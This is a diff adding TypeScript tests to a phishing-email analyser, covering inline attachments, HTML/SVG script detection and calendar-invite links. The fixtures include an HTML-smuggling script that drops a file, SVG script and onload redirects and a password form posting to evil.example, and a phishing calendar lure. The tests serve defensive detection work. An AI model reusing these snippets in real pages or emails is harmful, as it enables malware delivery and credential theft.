@@ -5,6 +5,9 @@ import { jsonRes, mockFetch, worker } from './helpers';
 import { costFor, resetRateLimitMemory } from '../worker/_lib/ratelimit';
 import { resolve } from '../worker/routes';
 import { parseSubmission } from '../shared/phishing/parse';
+import { computeVerdict } from '../shared/phishing/verdict';
+import { dedupeFindings } from '../shared/phishing/findings';
+import { SENDER_DONE, LINKS_DONE } from './fixtures/phishing-corpus';
 import { hashBytes } from '../shared/fileAnalysis';
 import {
   analyzeAttachmentBytes, analyzeAttachmentName, analyzeAttachmentSet, analyzeDroppedFile, convertFileReputation, failedReputationChecks, MAX_STATIC_BYTES, type Subject,
@@ -389,10 +392,34 @@ describe('the parse stage runs static analysis on embedded attachments', () => {
     assert.ok(r.limits.some((l) => /not inspected/.test(l)));
   });
 
-  it('inline parts are not analysed as attachments', async () => {
-    const r = await parseSubmission({ headers: eml(attach('logo.png', 'image/png', pe(), 'inline')) });
+  it('a real inline image referenced by cid: is not analysed as an attachment', async () => {
+    const png = Uint8Array.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, ...new Uint8Array(64)]);
+    const msg = ['From: a@b.example', 'Subject: Hi', 'MIME-Version: 1.0', 'Content-Type: multipart/related; boundary="X"', '', '--X', 'Content-Type: text/html', '', '<p>Hello</p><img src="cid:logo@x">',
+      '--X', 'Content-Type: image/png; name="logo.png"', 'Content-Disposition: inline; filename="logo.png"', 'Content-ID: <logo@x>', 'Content-Transfer-Encoding: base64', '', b64(png), '--X--'].join('\n');
+    const r = await parseSubmission({ headers: msg });
+    assert.equal(r.attachments[0].inline, true);
     assert.equal(r.checks.find((c) => c.id === 'attach.0.static')?.status, 'not_applicable');
     assert.equal(r.findings.filter((f) => f.dimension === 'attachment').length, 0);
+  });
+
+  // F-01 (26 Nov review): the sender chooses the disposition, so "inline" must not switch analysis off.
+  it('a part marked inline that is not a cid-referenced image is analysed, counted and never cleared', async () => {
+    const cases: [string, string, Uint8Array][] = [
+      ['update.exe', 'application/octet-stream', pe()],
+      ['logo.png', 'image/png', pe()],
+      ['invoice.html', 'text/html', text('<html><form action="https://evil.example/p"><input type="password"></form></html>')],
+      ['docs.zip', 'application/zip', buildZip([{ name: 'a.exe', data: 'MZ' }])],
+      ['image.svg', 'image/svg+xml', text('<svg xmlns="http://www.w3.org/2000/svg"><script>window.location="https://evil.example/"</script></svg>')],
+    ];
+    for (const [name, type, bytes] of cases) {
+      const r = await parseSubmission({ headers: eml(attach(name, type, bytes, 'inline')) });
+      assert.equal(r.attachments[0].inline, false, name);
+      assert.equal(r.checks.find((c) => c.id === 'attach.0.static')?.status, 'complete', name);
+      assert.ok(r.findings.some((f) => f.dimension === 'attachment' && f.severity !== 'info'), name);
+      const v = computeVerdict({ parse: r, findings: dedupeFindings(r.findings), checks: [...r.checks, ...SENDER_DONE, ...LINKS_DONE] });
+      assert.notEqual(v.label, 'likely_legitimate', name);
+      assert.ok(v.coverage < 1, `${name}: the attachment's hash lookups are part of coverage`);
+    }
   });
 
   it('analyzeAttachmentSet pairs embedded parts with their metadata by index', () => {
@@ -493,5 +520,67 @@ describe('POST /api/phishing/attachments', () => {
     assert.equal((await post('{nope', keys, true)).res.status, 400);
     assert.equal((await post('x'.repeat(9000), keys, true)).res.status, 413);
     assert.equal(mf.calls.length, 0);
+  });
+});
+
+/* --------------------------------------------- active script in HTML / SVG (26 Nov review, F-03) */
+
+describe('attachment_html_script_active', () => {
+  const verdictFor = async (name: string, type: string, bytes: Uint8Array) => {
+    const r = await parseSubmission({ headers: eml(attach(name, type, bytes)) });
+    return { r, v: computeVerdict({ parse: r, findings: dedupeFindings(r.findings), checks: [...r.checks, ...SENDER_DONE, ...LINKS_DONE] }) };
+  };
+
+  it('HTML smuggling (atob + Blob + a.download) is flagged high and the message is Suspicious', async () => {
+    const page = `<html><body><script>var d=atob("${'QUJD'.repeat(40)}");var b=new Blob([d],{type:"application/octet-stream"});var a=document.createElement("a");a.href=URL.createObjectURL(b);a.download="invoice.iso";a.click();</script></body></html>`;
+    const { r, v } = await verdictFor('Remittance.html', 'text/html', text(page));
+    const f = r.findings.find((x) => x.id === 'attachment_html_script_active');
+    assert.equal(f?.severity, 'high');
+    assert.ok(f?.evidence?.some((e) => /Blob/.test(e)));
+    assert.equal(v.label, 'suspicious');
+  });
+
+  it('an SVG with a script redirect is flagged and the message is Suspicious', async () => {
+    const { r, v } = await verdictFor('voicemail.svg', 'image/svg+xml', text('<svg xmlns="http://www.w3.org/2000/svg"><script>window.location="https://evil.example/login"</script></svg>'));
+    assert.ok(r.findings.some((x) => x.id === 'attachment_html_script_active'));
+    assert.equal(v.label, 'suspicious');
+  });
+
+  it('an SVG onload handler counts as script', () => {
+    const res = analyzeAttachmentBytes(text('<svg xmlns="http://www.w3.org/2000/svg" onload="location.href=\'https://evil.example\'"></svg>'), subj('a.svg'), 'image/svg+xml');
+    assert.ok(ids(res.findings).includes('attachment_html_script_active'));
+  });
+
+  it('a plain HTML receipt with no script stays clean', () => {
+    const res = analyzeAttachmentBytes(text('<html><body><h1>Receipt</h1><table><tr><td>Total</td><td>$12.00</td></tr></table><a href="https://shop.example/orders">Your orders</a></body></html>'), subj('receipt.html'), 'text/html');
+    assert.ok(!ids(res.findings).includes('attachment_html_script_active'));
+    assert.ok(!ids(res.findings).includes('attachment_html_credential_form'));
+  });
+
+  it('a page with harmless analytics script is not flagged', () => {
+    const res = analyzeAttachmentBytes(text('<html><head><script>window.dataLayer=window.dataLayer||[];function gtag(){dataLayer.push(arguments)}</script></head><body>Hi</body></html>'), subj('page.html'), 'text/html');
+    assert.ok(!ids(res.findings).includes('attachment_html_script_active'));
+  });
+});
+
+/* ------------------------------------------------ calendar invites (26 Nov review, F-03) */
+
+describe('calendar invites (.ics)', () => {
+  const ics = (description: string) => text(['BEGIN:VCALENDAR', 'VERSION:2.0', 'BEGIN:VEVENT', 'SUMMARY:Mandatory mailbox migration', `DESCRIPTION:${description}`, 'DTSTART:20261201T090000Z', 'END:VEVENT', 'END:VCALENDAR'].join('\r\n'));
+
+  it('FN12: the link in an .ics DESCRIPTION reaches r.links and the message is not Likely legitimate', async () => {
+    // the URL is folded across two lines, as calendar clients write long values
+    const body = ics('Your mailbox password expires today. Sign in to keep your account active:\\nhttps://mailbox-migr\r\n ation.example/login?u=1');
+    const r = await parseSubmission({ headers: eml(attach('invite.ics', 'text/calendar', body)) });
+    assert.ok(r.links.some((l) => l.normalized.startsWith('https://mailbox-migration.example/login')), r.links.map((l) => l.normalized).join(', '));
+    assert.equal(r.findings.find((f) => f.id === 'attachment_calendar_links')?.severity, 'medium');
+    const v = computeVerdict({ parse: r, findings: dedupeFindings(r.findings), checks: [...r.checks, ...SENDER_DONE, ...LINKS_DONE] });
+    assert.notEqual(v.label, 'likely_legitimate');
+  });
+
+  it('an ordinary Teams invite is at most a low, unscored note', () => {
+    const res = analyzeAttachmentBytes(ics('Join the meeting: https://teams.microsoft.com/l/meetup-join/abc'), subj('meeting.ics'), 'text/calendar');
+    const f = res.findings.find((x) => x.id === 'attachment_calendar_links');
+    assert.equal(f?.severity, 'low');
   });
 });
